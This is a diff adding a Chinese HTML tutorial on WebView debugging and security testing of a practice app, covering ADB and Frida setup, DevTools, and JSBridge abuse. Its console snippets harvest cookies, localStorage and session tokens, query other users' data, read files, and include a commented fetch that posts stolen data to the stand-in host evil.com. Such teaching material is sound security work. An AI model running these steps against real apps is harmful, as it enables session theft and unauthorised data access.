@@ -1,0 +1,1222 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WebView 调试 从零到精通 - 完整教程</title>
+    <style>
+        *{box-sizing:border-box;margin:0;padding:0}
+        body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Microsoft YaHei",sans-serif;line-height:1.9;color:#333;background:#f5f5f5;padding:10px;font-size:15px;word-wrap:break-word;overflow-wrap:break-word}
+        .container{max-width:100%;margin:0 auto}
+        h1{font-size:28px;color:#0d47a1;text-align:center;padding:20px 0;border-bottom:4px solid #0d47a1;margin-bottom:24px}
+        h2{font-size:22px;color:#fff;background:linear-gradient(135deg,#1565c0,#0d47a1);padding:14px 16px;border-radius:8px;margin:28px 0 14px;box-shadow:0 2px 8px rgba(0,0,0,.2);word-wrap:break-word;overflow-wrap:break-word}
+        h3{font-size:19px;color:#1565c0;margin:24px 0 12px;padding-left:14px;border-left:4px solid #1565c0}
+        h4{font-size:16px;color:#37474f;margin:18px 0 8px}
+        h5{font-size:14px;color:#546e7a;margin:14px 0 6px}
+        p{margin-bottom:12px}
+        pre{background:#1e1e1e;color:#d4d4d4;padding:14px;border-radius:8px;font-size:13px;line-height:1.5;margin:12px 0;position:relative;border:1px solid #444;white-space:pre-wrap;word-wrap:break-word;overflow-wrap:break-word;max-width:100%;overflow-x:auto}
+        code{background:#e8e8e8;color:#c7254e;padding:2px 5px;border-radius:3px;font-size:13px;font-family:Consolas,Monaco,monospace;word-wrap:break-word;overflow-wrap:break-word}
+        pre code{background:none;color:inherit;padding:0;word-wrap:break-word}
+        .card{background:#fff;border-radius:10px;padding:16px;margin-bottom:16px;box-shadow:0 2px 8px rgba(0,0,0,.08);overflow:hidden}
+        table{width:100%;border-collapse:collapse;margin:14px 0;font-size:14px;display:block;overflow-x:auto;-webkit-overflow-scrolling:touch}
+        th,td{border:1px solid #ddd;padding:8px 10px;text-align:left}
+        th{background:#e3f2fd;color:#1565c0;white-space:nowrap}
+        td{white-space:normal}
+        tr:nth-child(even){background:#fafafa}
+        ul,ol{margin:10px 0 10px 24px}
+        li{margin-bottom:8px}
+        .steps{counter-reset:step;margin:16px 0}
+        .step{position:relative;padding-left:56px;margin-bottom:24px;min-height:40px}
+        .step::before{counter-increment:step;content:counter(step);position:absolute;left:0;top:0;width:40px;height:40px;background:linear-gradient(135deg,#1565c0,#0d47a1);color:#fff;border-radius:50%;display:flex;align-items:center;justify-content:center;font-weight:bold;font-size:18px;box-shadow:0 2px 6px rgba(21,101,192,.4)}
+        .step h4{margin:0 0 6px;color:#1565c0}
+        .tip{background:#e8f5e9;border:1px solid #a5d6a7;border-radius:8px;padding:14px 14px 14px 48px;margin:14px 0;position:relative}
+        .tip::before{content:"💡";position:absolute;left:14px;top:12px;font-size:20px}
+        .tip-title{font-weight:bold;color:#2e7d32;display:block;margin-bottom:4px}
+        .warning{background:#fff3e0;border:1px solid #ffcc80;border-radius:8px;padding:14px 14px 14px 48px;margin:14px 0;position:relative}
+        .warning::before{content:"⚠️";position:absolute;left:14px;top:12px;font-size:20px}
+        .warning-title{font-weight:bold;color:#e65100;display:block;margin-bottom:4px}
+        .danger{background:#ffebee;border:1px solid #ef9a9a;border-radius:8px;padding:14px 14px 14px 48px;margin:14px 0;position:relative}
+        .danger::before{content:"🚫";position:absolute;left:14px;top:12px;font-size:20px}
+        .danger-title{font-weight:bold;color:#c62828;display:block;margin-bottom:4px}
+        .info{background:#e3f2fd;border:1px solid #90caf9;border-radius:8px;padding:14px 14px 14px 48px;margin:14px 0;position:relative}
+        .info::before{content:"ℹ️";position:absolute;left:14px;top:12px;font-size:20px}
+        .info-title{font-weight:bold;color:#1565c0;display:block;margin-bottom:4px}
+        .success{background:#e8f5e9;border:2px solid #4caf50;border-radius:8px;padding:16px;margin:14px 0}
+        .success::before{content:"✅ 成功!";display:block;font-weight:bold;color:#2e7d32;margin-bottom:6px;font-size:14px}
+        .toc{background:linear-gradient(135deg,#1a237e,#0d47a1);border-radius:12px;padding:24px;margin-bottom:28px;color:#fff}
+        .toc h3{color:#fff;border:none;padding:0;margin:0 0 14px}
+        .toc a{color:#bbdefb;text-decoration:none;display:block;padding:4px 0}
+        .toc a:hover{color:#fff;text-decoration:underline}
+        .toc .ch{font-weight:bold;font-size:15px;margin-top:10px;color:#fff}
+        .arch{background:#263238;color:#aed581;padding:14px;border-radius:8px;font-family:monospace;font-size:11px;line-height:1.4;overflow-x:auto;margin:14px 0;white-space:pre;max-width:100%;-webkit-overflow-scrolling:touch}
+        .tag{display:inline-block;padding:3px 10px;border-radius:14px;font-size:12px;font-weight:600;margin:2px}
+        .tag.red{background:#ffebee;color:#c62828}
+        .tag.blue{background:#e3f2fd;color:#1565c0}
+        .tag.green{background:#e8f5e9;color:#2e7d32}
+        .tag.orange{background:#fff3e0;color:#e65100}
+        .tag.purple{background:#f3e5f5;color:#6a1b9a}
+        details{background:#fafafa;border:1px solid #e0e0e0;border-radius:8px;padding:14px;margin:12px 0}
+        summary{cursor:pointer;font-weight:bold;color:#1565c0;font-size:15px;padding:4px 0}
+        details[open] summary{margin-bottom:12px;border-bottom:1px solid #e0e0e0;padding-bottom:8px}
+        .exercise{background:linear-gradient(135deg,#f3e5f5,#ede7f6);border:2px dashed #9c27b0;border-radius:10px;padding:20px;margin:20px 0}
+        .exercise h4{color:#6a1b9a;margin:0 0 10px;font-size:17px}
+        .exercise::before{content:"🏋️ 动手练习";display:block;font-weight:bold;color:#6a1b9a;margin-bottom:8px;font-size:14px}
+        .copy-btn{position:absolute;top:8px;right:8px;background:#455a64;color:#fff;border:none;padding:4px 12px;border-radius:4px;font-size:11px;cursor:pointer;opacity:.8;z-index:10}
+        .copy-btn:hover{opacity:1;background:#37474f}
+        .key{background:#333;color:#ffd54f;padding:2px 8px;border-radius:4px;font-family:monospace;font-size:13px;border:1px solid #555}
+        hr{border:none;border-top:2px solid #e0e0e0;margin:32px 0}
+        .screenshot{background:#f0f0f0;border:2px solid #ccc;border-radius:8px;padding:20px;margin:12px 0;text-align:center;font-style:italic;color:#666}
+        .progress-bar{position:fixed;top:0;left:0;height:4px;background:linear-gradient(90deg,#1565c0,#9c27b0,#f44336);z-index:99999;transition:width .3s}
+        .flow{display:flex;align-items:center;justify-content:center;flex-wrap:wrap;margin:16px 0;gap:8px}
+        .flow-item{background:#e3f2fd;border:2px solid #1565c0;border-radius:8px;padding:10px 16px;font-weight:500;font-size:14px}
+        .flow-arrow{color:#1565c0;font-size:24px;font-weight:bold}
+        @media(max-width:600px){
+            body{padding:6px;font-size:14px}
+            h1{font-size:20px;padding:12px 0}
+            h2{font-size:17px;padding:10px 12px;margin:20px 0 10px}
+            h3{font-size:15px;margin:16px 0 8px;padding-left:10px}
+            h4{font-size:14px}
+            pre{font-size:12px;padding:10px;line-height:1.4}
+            .arch{font-size:10px;padding:10px}
+            .card{padding:12px;margin-bottom:12px}
+            .step{padding-left:44px;margin-bottom:16px}
+            .step::before{width:32px;height:32px;font-size:14px}
+            .toc{padding:14px}
+            .toc a{font-size:13px}
+            .tip,.warning,.danger,.info{padding:10px 10px 10px 40px;font-size:13px}
+            .exercise{padding:12px}
+            .flow-item{font-size:12px;padding:6px 10px}
+            .flow{flex-direction:column}
+            .flow-arrow{transform:rotate(90deg)}
+            .tag{font-size:10px;padding:2px 6px}
+            table{font-size:12px}
+            th,td{padding:6px 8px}
+            code{font-size:12px}
+            details{padding:10px}
+        }
+    </style>
+</head>
+<body>
+<div class="progress-bar" id="progressBar"></div>
+<div class="container">
+
+<h1>🔍 WebView 调试从零到精通<br><span style="font-size:16px;color:#666">傻瓜式完整教程 - 看这一篇就够了</span></h1>
+
+<p style="text-align:center;color:#666;margin-bottom:24px">
+    <span class="tag green">适合零基础</span>
+    <span class="tag blue">手把手教学</span>
+    <span class="tag purple">实战为主</span>
+    <span class="tag orange">含完整练习</span>
+</p>
+
+<!-- 目录 -->
+<div class="toc">
+    <h3>📑 完整目录 (点击跳转)</h3>
+    <p class="ch">📦 准备工作</p>
+    <a href="#prep">0. 你需要准备什么 (手机、电脑、软件)</a>
+    <a href="#install">0.1 安装所有工具 (图文步骤)</a>
+
+    <p class="ch">📖 第一部分：WebView 基础知识</p>
+    <a href="#ch1">1. 什么是 WebView？</a>
+    <a href="#ch1-2">2. WebView 能做什么？</a>
+    <a href="#ch1-3">3. WebView 的安全配置</a>
+
+    <p class="ch">📖 第二部分：Chrome DevTools 调试</p>
+    <a href="#ch2">4. 什么是 WebView 调试？</a>
+    <a href="#ch2-1">5. 开启调试的 3 种方法</a>
+    <a href="#ch2-2">6. 连接 Chrome DevTools (超详细步骤)</a>
+    <a href="#ch2-3">7. DevTools 各面板详解</a>
+    <a href="#ch2-4">8. Console 执行 JS 完全指南</a>
+
+    <p class="ch">📖 第三部分：Frida 动态调试</p>
+    <a href="#ch3">9. Frida 是什么？</a>
+    <a href="#ch3-1">10. 安装 Frida (保姆级教程)</a>
+    <a href="#ch3-2">11. Frida 第一个脚本</a>
+    <a href="#ch3-3">12. Hook 方法 - 拦截和修改</a>
+    <a href="#ch3-4">13. 用 Frida 强制开启 WebView 调试</a>
+
+    <p class="ch">📖 第四部分：实战漏洞测试</p>
+    <a href="#ch4">14. JSBridge 安全测试</a>
+    <a href="#ch4-1">15. XSS 漏洞 - 窃取用户会话</a>
+    <a href="#ch4-2">16. 支付金额篡改</a>
+    <a href="#ch4-3">17. 越权访问</a>
+    <a href="#ch4-4">18. 任意文件读取</a>
+
+    <p class="ch">📖 第五部分：进阶与防御</p>
+    <a href="#ch5">19. 高级 Frida 技巧</a>
+    <a href="#ch5-1">20. 安全防御措施</a>
+    <a href="#ch5-2">21. 常见问题 FAQ</a>
+
+    <p class="ch">📋 附录</p>
+    <a href="#appendix">速查手册 & 命令大全</a>
+</div>
+
+<!-- ==================== 准备工作 ==================== -->
+<div class="card" id="prep">
+<h2>📦 0. 你需要准备什么</h2>
+
+<p>在开始之前，请确保你有以下东西：</p>
+
+<table>
+<tr><th>类别</th><th>你需要</th><th>说明</th><th>没有怎么办？</th></tr>
+<tr>
+    <td><strong>电脑</strong></td>
+    <td>Windows 10/11</td>
+    <td>Mac 也可以</td>
+    <td>借一台或用虚拟机</td>
+</tr>
+<tr>
+    <td><strong>手机</strong></td>
+    <td>Android 手机</td>
+    <td>Android 5.0 以上</td>
+    <td>模拟器也行 (推荐 MuMu)</td>
+</tr>
+<tr>
+    <td><strong>数据线</strong></td>
+    <td>USB 数据线</td>
+    <td>能传数据的，不是只能充电的！</td>
+    <td>买一根，几块钱</td>
+</tr>
+<tr>
+    <td><strong>Android Studio</strong></td>
+    <td>最新版</td>
+    <td>用来编译运行 APP</td>
+    <td>去官网下载安装</td>
+</tr>
+<tr>
+    <td><strong>Chrome 浏览器</strong></td>
+    <td>最新版</td>
+    <td>用来调试 WebView</td>
+    <td>一般电脑都有</td>
+</tr>
+<tr>
+    <td><strong>Python</strong></td>
+    <td>3.8+</td>
+    <td>运行 Frida 需要</td>
+    <td>去 python.org 下载</td>
+</tr>
+<tr>
+    <td><strong>Root (可选)</strong></td>
+    <td>手机 Root</td>
+    <td>Frida 需要 root 权限</td>
+    <td>用模拟器自带 root</td>
+</tr>
+</table>
+
+<div class="warning">
+    <span class="warning-title">重要提示</span>
+    USB 线必须是<strong>数据线</strong>！很多便宜的线只能充电不能传数据。如果连上电脑后手机没有弹出"允许 USB 调试"，换一根线试试。
+</div>
+</div>
+
+<div class="card" id="install">
+<h2>🔧 0.1 安装所有工具 (保姆级)</h2>
+
+<div class="steps">
+<div class="step">
+    <h4>安装 Android Studio</h4>
+    <p>1. 打开浏览器，访问 <code>https://developer.android.com/studio</code></p>
+    <p>2. 点击 "Download Android Studio" 下载</p>
+    <p>3. 双击下载的 exe 文件，一路点 Next 安装</p>
+    <p>4. 安装完成后打开，会自动下载 SDK (第一次要等很久，去喝杯咖啡)</p>
+    <p>5. 等 "Setting up Android SDK" 进度条走完，点 Finish</p>
+</div>
+
+<div class="step">
+    <h4>手机开启开发者模式</h4>
+    <p>1. 打开手机 <strong>设置</strong></p>
+    <p>2. 找到 <strong>"关于手机"</strong> (可能在"我的设备"里)</p>
+    <p>3. 找到 <strong>"版本号"</strong> 或 <strong>"编译编号"</strong></p>
+    <p>4. <strong>连续点击 7 次</strong>，直到提示"您已进入开发者模式"</p>
+    <p>5. 返回设置，找到 <strong>"开发者选项"</strong> (可能在"更多设置"或"系统"里)</p>
+    <p>6. 打开 <strong>"USB 调试"</strong> 开关</p>
+</div>
+
+<div class="step">
+    <h4>连接手机到电脑</h4>
+    <p>1. 用 USB 数据线连接手机和电脑</p>
+    <p>2. 手机上会弹出 <strong>"允许 USB 调试吗？"</strong></p>
+    <p>3. 勾选 <strong>"一律允许"</strong>，然后点 <strong>"确定"</strong></p>
+    <p>4. 打开电脑的命令行 (Win+R → 输入 cmd → 回车)</p>
+    <p>5. 输入 <code>adb devices</code> 回车</p>
+    <pre><code># 如果看到类似这样的输出，说明连接成功：
+List of devices attached
+ABC12345    device
+
+# 如果显示 "unauthorized"，看手机上有没有弹出授权框
+# 如果什么都没有，检查：数据线、驱动、USB调试开关</code></pre>
+</div>
+
+<div class="step">
+    <h4>安装 Python</h4>
+    <p>1. 访问 <code>https://python.org/downloads</code></p>
+    <p>2. 下载最新版 Python</p>
+    <p>3. 安装时<strong>一定要勾选 "Add Python to PATH"</strong>！</p>
+    <p>4. 安装完成后，打开 cmd 输入 <code>python --version</code> 验证</p>
+    <pre><code># 应该显示版本号，如：
+Python 3.11.5</code></pre>
+</div>
+
+<div class="step">
+    <h4>安装 Frida 工具</h4>
+    <p>1. 打开 cmd，输入：</p>
+    <pre><code>pip install frida-tools</code></pre>
+    <p>2. 等安装完成，输入 <code>frida --version</code> 验证</p>
+    <pre><code># 应该显示版本号，如：
+16.1.0</code></pre>
+</div>
+
+<div class="step">
+    <h4>下载并安装 frida-server 到手机</h4>
+    <p>1. 先查看手机 CPU 架构：</p>
+    <pre><code>adb shell getprop ro.product.cpu.abi
+# 通常输出: arm64-v8a 或 armeabi-v7a</code></pre>
+    <p>2. 去 Frida 发布页下载对应版本：<code>https://github.com/frida/frida/releases</code></p>
+    <p>3. 下载 <code>frida-server-xx.x.x-android-arm64.xz</code> (根据你的手机架构)</p>
+    <p>4. 解压 xz 文件 (可以用 7-Zip)</p>
+    <p>5. 推送到手机：</p>
+    <pre><code>adb push frida-server /data/local/tmp/
+adb shell "chmod 755 /data/local/tmp/frida-server"</code></pre>
+</div>
+
+<div class="step">
+    <h4>启动 frida-server</h4>
+    <pre><code># 在 cmd 中执行：
+adb shell "su -c '/data/local/tmp/frida-server &'"
+
+# 验证是否启动成功：
+frida-ps -U | head
+
+# 如果看到进程列表，说明 Frida 已经就绪！
+# 如果报错 "unable to connect"，检查：
+#   1. 手机是否 root
+#   2. frida-server 版本是否和电脑 frida 版本一致
+#   3. 重新推一遍 frida-server</code></pre>
+</div>
+</div>
+
+<div class="success">
+如果你完成了以上所有步骤，恭喜！你的环境已经准备好了。现在开始学习 WebView！
+</div>
+
+<div class="tip">
+    <span class="tip-title">懒人方案</span>
+    如果上面步骤太多，最简单的方案：用 <strong>MuMu 模拟器</strong>，自带 root，自带 adb 连接。下载安装后直接用。
+</div>
+</div>
+
+<!-- ==================== 第一部分：WebView 基础 ==================== -->
+<div class="card" id="ch1">
+<h2>📖 第一部分：WebView 基础知识</h2>
+
+<h3>1. 什么是 WebView？</h3>
+
+<p><strong>大白话解释：</strong>WebView 就是嵌在 APP 里面的一个"迷你浏览器"。</p>
+
+<p>你平时用微信、支付宝、淘宝，里面很多页面其实不是 APP 原生写的，而是用网页技术 (HTML/CSS/JS) 写的，然后通过 WebView 显示出来。</p>
+
+<div class="info">
+    <span class="info-title">为什么要用 WebView？</span>
+    <ul>
+        <li><strong>更新快</strong>：网页改完直接生效，不用重新发版</li>
+        <li><strong>开发快</strong>：前端程序员就能写，不用学 Android</li>
+        <li><strong>跨平台</strong>：一套网页代码，iOS 和 Android 都能用</li>
+        <li><strong>省空间</strong>：不用把页面代码打包进 APP</li>
+    </ul>
+</div>
+
+<div class="arch">
+你手机上的 APP
+┌─────────────────────────────────┐
+│  ┌───────────────────────────┐  │
+│  │        原生部分            │  │
+│  │  (Java/Kotlin 写的)       │  │
+│  │                           │  │
+│  │  ┌─────────────────────┐  │  │
+│  │  │     WebView         │  │  │  ← 这就是"迷你浏览器"
+│  │  │  ┌───────────────┐  │  │  │
+│  │  │  │  网页内容      │  │  │  │  ← 里面显示的是网页
+│  │  │  │  HTML/JS/CSS  │  │  │  │
+│  │  │  └───────────────┘  │  │  │
+│  │  └─────────────────────┘  │  │
+│  └───────────────────────────┘  │
+└─────────────────────────────────┘
+</div>
+
+<h3 id="ch1-2">2. WebView 能做什么？</h3>
+
+<p>WebView 不只是显示网页，它还能让<strong>网页和 APP 互相通信</strong>：</p>
+
+<table>
+<tr><th>功能</th><th>说明</th><th>例子</th></tr>
+<tr>
+    <td>网页 ↔ APP</td>
+    <td>JS 可以调用 Java 方法</td>
+    <td>网页点"拍照"→ 调用 APP 相机</td>
+</tr>
+<tr>
+    <td>APP → 网页</td>
+    <td>Java 可以执行 JS 代码</td>
+    <td>APP 通知网页"支付成功"</td>
+</tr>
+<tr>
+    <td>读取本地数据</td>
+    <td>网页可以读取 APP 的数据</td>
+    <td>获取用户信息、Token</td>
+</tr>
+</table>
+
+<p>这种通信机制叫做 <strong>JSBridge</strong>（JavaScript 桥梁）。</p>
+
+<div class="danger">
+    <span class="danger-title">安全关键点</span>
+    JSBridge 就像一座桥，连通了网页和 APP 的核心功能。如果桥没有设防（安全配置不当），攻击者就可以通过网页偷走 APP 的数据、冒充用户操作！
+</div>
+
+<h3 id="ch1-3">3. WebView 的安全配置</h3>
+
+<p>WebView 有很多开关可以控制，每个开关都和安全有关：</p>
+
+<table>
+<tr><th>开关名</th><th>干什么的</th><th>开着有什么风险</th></tr>
+<tr>
+    <td><code>setJavaScriptEnabled(true)</code></td>
+    <td>允许网页执行 JS 代码</td>
+    <td><span class="tag red">高</span> 可能有 XSS</td>
+</tr>
+<tr>
+    <td><code>setAllowFileAccess(true)</code></td>
+    <td>允许访问手机上的文件</td>
+    <td><span class="tag red">高</span> 文件泄露</td>
+</tr>
+<tr>
+    <td><code>setAllowUniversalAccessFromFileURLs(true)</code></td>
+    <td>允许本地页面跨域请求</td>
+    <td><span class="tag red">高</span> 跨域攻击</td>
+</tr>
+<tr>
+    <td><code>setWebContentsDebuggingEnabled(true)</code></td>
+    <td>允许远程调试</td>
+    <td><span class="tag red">高</span> 数据可被窃取</td>
+</tr>
+<tr>
+    <td><code>setDomStorageEnabled(true)</code></td>
+    <td>允许本地存储</td>
+    <td><span class="tag orange">中</span> 数据残留</td>
+</tr>
+</table>
+
+<div class="tip">
+    <span class="tip-title">本 APP 可以控制这些开关</span>
+    打开本 APP → 点击"安全设置"，你可以手动开关每一个配置项，亲眼看到不同配置的效果。
+</div>
+</div>
+
+<!-- ==================== 第二部分：Chrome DevTools ==================== -->
+<div class="card" id="ch2">
+<h2>📖 第二部分：Chrome DevTools 调试</h2>
+
+<h3>4. 什么是 WebView 调试？</h3>
+
+<p><strong>简单说：</strong>让你可以用电脑上的 Chrome 浏览器，远程操控手机 APP 里的网页。</p>
+
+<p>调试的时候你可以：</p>
+<ul>
+    <li>👀 <strong>看到</strong>网页的完整 HTML 结构</li>
+    <li>💻 <strong>执行</strong>任意 JavaScript 代码</li>
+    <li>🌐 <strong>监控</strong>所有网络请求</li>
+    <li>💾 <strong>查看</strong>Cookie、LocalStorage 等存储的数据</li>
+    <li>✏️ <strong>修改</strong>页面内容（用于验证漏洞）</li>
+</ul>
+
+<div class="danger">
+    <span class="danger-title">这就是为什么调试很危险！</span>
+    如果 Release 版 APP 的调试没关，攻击者可以：
+    <ul>
+        <li>用 Chrome DevTools 读取用户的所有 Cookie 和 Token</li>
+        <li>执行 JS 代码冒充用户操作</li>
+        <li>窃取 JSBridge 接口返回的敏感数据</li>
+        <li>注入钓鱼页面骗取密码</li>
+    </ul>
+</div>
+
+<h3 id="ch2-1">5. 开启调试的 3 种方法</h3>
+
+<h4>方法一：代码里写死 (开发时用)</h4>
+<pre><code><span style="color:#6a9955">// 在 Java 代码中加这一行</span>
+WebView.setWebContentsDebuggingEnabled(<span style="color:#569cd6">true</span>);</code></pre>
+<p>问题：需要改代码重新编译，对已经发布的 APP 没用。</p>
+
+<h4>方法二：APP 内开关 (本 APP 提供)</h4>
+<p>打开本 APP → 安全设置 → 开启"WebView 调试"</p>
+<p>原理：调用了上面的那个 API。</p>
+
+<h4>方法三：Frida 强制开启 (安全测试必备)</h4>
+<pre><code><span style="color:#6a9955">// 用 Frida 在运行时强制开启，不需要改代码！</span>
+Java.perform(<span style="color:#569cd6">function</span>() {
+    Java.use(<span style="color:#ce9178">"android.webkit.WebView"</span>)
+        .setWebContentsDebuggingEnabled(<span style="color:#569cd6">true</span>);
+});</code></pre>
+<p>这就是 Frida 的厉害之处：即使 APP 没开调试，也能强制打开！</p>
+
+<h3 id="ch2-2">6. 连接 Chrome DevTools (超详细步骤)</h3>
+
+<div class="steps">
+<div class="step">
+    <h4>确保 APP 的调试已开启</h4>
+    <p>打开本 APP → 点击 <strong>"安全设置"</strong> → 打开 <strong>"开启 WebView 调试"</strong> 开关 → 保存返回</p>
+    <p>首页上方应该显示：<strong>"调试状态: ✅ 已开启"</strong></p>
+</div>
+
+<div class="step">
+    <h4>进入一个 WebView 页面</h4>
+    <p>点击任意测试按钮，比如 <strong>"JSBridge 接口测试"</strong></p>
+    <p>这会让 WebView 加载一个网页，调试目标就是这个页面</p>
+</div>
+
+<div class="step">
+    <h4>电脑打开 Chrome 浏览器</h4>
+    <p>在 Chrome 地址栏输入（可以直接复制粘贴）：</p>
+    <pre><code>chrome://inspect/#devices</code></pre>
+    <p>确保勾选了 <strong>"Discover USB devices"</strong></p>
+</div>
+
+<div class="step">
+    <h4>找到你的手机和 WebView</h4>
+    <p>在页面下方的 "Remote Target" 区域，你应该能看到：</p>
+    <pre><code>WebView 安全测试
+file:///android_asset/jsbridge_test.html
+[inspect]</code></pre>
+    <p>如果看不到，排查：</p>
+    <ul>
+        <li>USB 线连接是否正常 → 执行 <code>adb devices</code> 看</li>
+        <li>APP 的调试开关是否开启</li>
+        <li>是否已经进入了一个 WebView 页面</li>
+        <li>Chrome 版本是否太旧 → 更新到最新版</li>
+    </ul>
+</div>
+
+<div class="step">
+    <h4>点击 [inspect] 开始调试！</h4>
+    <p>会弹出一个新窗口，这就是 DevTools！</p>
+    <p>第一次打开可能会白屏一下，等几秒就好了。</p>
+</div>
+</div>
+
+<div class="success">
+连接成功！你现在可以调试手机 APP 里的网页了！下面教你怎么用各个面板。
+</div>
+
+<h3 id="ch2-3">7. DevTools 各面板详解</h3>
+
+<h4>🔤 Console 面板 (最常用！)</h4>
+<p>可以在这里执行任意 JavaScript 代码。</p>
+<p>这是安全测试最重要的面板，所有操作都在这里完成。</p>
+
+<h4>📄 Elements 面板</h4>
+<p>查看和修改网页的 HTML 结构。</p>
+<p>双击任意元素可以直接编辑，用于：</p>
+<ul>
+    <li>验证 XSS：修改页面内容看是否执行</li>
+    <li>钓鱼测试：修改页面文字和按钮</li>
+</ul>
+
+<h4>🌐 Network 面板</h4>
+<p>监控所有网络请求。</p>
+<p>可以看到：请求了什么 URL、发送了什么数据、服务器返回了什么。</p>
+
+<h4>💾 Application 面板</h4>
+<p>查看所有本地存储的数据：</p>
+<ul>
+    <li><strong>Local Storage</strong>：长期存储的数据</li>
+    <li><strong>Session Storage</strong>：临时存储的数据</li>
+    <li><strong>Cookies</strong>：Cookie 信息</li>
+</ul>
+
+<h3 id="ch2-4">8. Console 执行 JS 完全指南</h3>
+
+<h4>基础操作 (先试试这些)</h4>
+<pre><code><span style="color:#6a9955">// 在 Console 里输入这些代码，按回车执行</span>
+
+<span style="color:#6a9955">// 1. 弹个窗</span>
+alert(<span style="color:#ce9178">"Hello WebView!"</span>);
+
+<span style="color:#6a9955">// 2. 查看当前网页地址</span>
+window.location.href;
+
+<span style="color:#6a9955">// 3. 查看 Cookie (重要！)</span>
+document.cookie;
+
+<span style="color:#6a9955">// 4. 查看网页标题</span>
+document.title;
+
+<span style="color:#6a9955">// 5. 查看 User-Agent</span>
+navigator.userAgent;</code></pre>
+
+<h4>JSBridge 操作 (本 APP 专用)</h4>
+<pre><code><span style="color:#6a9955">// 1. 检查 JSBridge 是否存在</span>
+<span style="color:#569cd6">typeof</span> window.TestBridge;
+<span style="color:#6a9955">// 返回 "object" 说明存在</span>
+
+<span style="color:#6a9955">// 2. 列出所有可用的方法</span>
+Object.keys(window.TestBridge);
+<span style="color:#6a9955">// 返回: ["getUserInfo", "pay", "readFile", ...]</span>
+
+<span style="color:#6a9955">// 3. 获取当前用户信息</span>
+<span style="color:#569cd6">var</span> info = window.TestBridge.getUserInfo();
+console.log(info);
+<span style="color:#6a9955">// 返回 JSON 字符串，包含用户名、密码、token 等</span>
+
+<span style="color:#6a9955">// 4. 解析 JSON 看具体内容</span>
+<span style="color:#569cd6">var</span> data = JSON.parse(info);
+data.username;   <span style="color:#6a9955">// "testuser"</span>
+data.password;   <span style="color:#6a9955">// "admin123" ← 密码泄露了！</span>
+data.token;      <span style="color:#6a9955">// "eyJhbGci..." ← token 也泄露了！</span>
+
+<span style="color:#6a9955">// 5. 获取登录后的会话信息</span>
+<span style="color:#569cd6">var</span> session = window.TestBridge.getSessionInfo();
+console.log(session);
+<span style="color:#6a9955">// 返回: Token、SessionID、API Key 等全部敏感信息</span>
+
+<span style="color:#6a9955">// 6. 越权查询其他用户</span>
+<span style="color:#569cd6">var</span> other = window.TestBridge.getUserInfo(<span style="color:#ce9178">"10087"</span>);
+console.log(JSON.parse(other));
+<span style="color:#6a9955">// 可以查询任意用户的信息！</span>
+
+<span style="color:#6a9955">// 7. 读取手机上的文件</span>
+<span style="color:#569cd6">var</span> file = window.TestBridge.readFile(<span style="color:#ce9178">"/proc/self/status"</span>);
+console.log(file);
+
+<span style="color:#6a9955">// 8. 读取 SharedPreferences</span>
+<span style="color:#569cd6">var</span> prefs = window.TestBridge.getSharedPrefs(<span style="color:#ce9178">"user_session"</span>);
+console.log(prefs);</code></pre>
+
+<h4>窃取会话数据 (XSS 演示)</h4>
+<pre><code><span style="color:#6a9955">// 模拟 XSS 攻击窃取所有数据</span>
+
+<span style="color:#6a9955">// 窃取 Cookie</span>
+<span style="color:#569cd6">var</span> cookies = document.cookie;
+console.log(<span style="color:#ce9178">"窃取的 Cookie: "</span> + cookies);
+
+<span style="color:#6a9955">// 窃取 LocalStorage</span>
+<span style="color:#569cd6">for</span> (<span style="color:#569cd6">var</span> i = 0; i < localStorage.length; i++) {
+    <span style="color:#569cd6">var</span> key = localStorage.key(i);
+    console.log(key + <span style="color:#ce9178">" = "</span> + localStorage.getItem(key));
+}
+
+<span style="color:#6a9955">// 窃取 JSBridge 会话信息</span>
+<span style="color:#569cd6">var</span> session = window.TestBridge.getSessionInfo();
+console.log(<span style="color:#ce9178">"窃取的会话: "</span> + session);
+
+<span style="color:#6a9955">// 模拟外传到攻击者服务器</span>
+<span style="color:#569cd6">var</span> stolen = {
+    cookies: document.cookie,
+    session: session,
+    url: window.location.href,
+    time: <span style="color:#569cd6">new</span> Date().toISOString()
+};
+console.log(<span style="color:#ce9178">"准备发送到 evil.com: "</span>, JSON.stringify(stolen));
+<span style="color:#6a9955">// 真实攻击会: fetch("https://evil.com/steal", {method:"POST", body:JSON.stringify(stolen)})</span></code></pre>
+
+<div class="exercise">
+    <h4>练习1：Chrome DevTools 初体验</h4>
+    <ol>
+        <li>打开本 APP → 安全设置 → 开启调试</li>
+        <li>进入 "JSBridge 接口测试" 页面</li>
+        <li>Chrome 打开 <code>chrome://inspect/#devices</code></li>
+        <li>点击 inspect 连接</li>
+        <li>在 Console 输入 <code>alert("Hacked!")</code> 回车</li>
+        <li>应该看到手机上弹出了窗口！</li>
+        <li>输入 <code>document.cookie</code> 查看 Cookie</li>
+        <li>输入 <code>Object.keys(window.TestBridge)</code> 查看所有接口</li>
+    </ol>
+</div>
+</div>
+
+<!-- ==================== 第三部分：Frida ==================== -->
+<div class="card" id="ch3">
+<h2>📖 第三部分：Frida 动态调试</h2>
+
+<h3>9. Frida 是什么？</h3>
+
+<p><strong>大白话：</strong>Frida 是一个"遥控器"，可以远程控制正在运行的 APP。</p>
+
+<p>它能做到：</p>
+<ul>
+    <li>🎣 <strong>Hook</strong>：拦截 APP 里的任何方法，看它被调用了什么参数、返回了什么</li>
+    <li>✏️ <strong>修改</strong>：改变方法的参数或返回值</li>
+    <li>📞 <strong>调用</strong>：主动调用 APP 里的任何方法</li>
+    <li>🔓 <strong>绕过</strong>：跳过安全检查、强制开启调试</li>
+</ul>
+
+<div class="info">
+    <span class="info-title">为什么需要 Frida？</span>
+    <p>Chrome DevTools 需要 APP 开启调试才能连接。但很多 APP 默认不开调试。</p>
+    <p>Frida 可以<strong>强制开启调试</strong>，即使 APP 代码里写死了关闭！</p>
+</div>
+
+<h3 id="ch3-1">10. 安装 Frida (保姆级)</h3>
+
+<p>如果你按照前面的"准备工作"已经装好了，这步可以跳过。</p>
+
+<pre><code><span style="color:#6a9955"># 第1步：安装电脑端 Frida</span>
+pip install frida-tools
+
+<span style="color:#6a9955"># 第2步：验证安装</span>
+frida --version
+<span style="color:#6a9955"># 应该显示版本号，如 16.1.0</span>
+
+<span style="color:#6a9955"># 第3步：查看手机 CPU 架构</span>
+adb shell getprop ro.product.cpu.abi
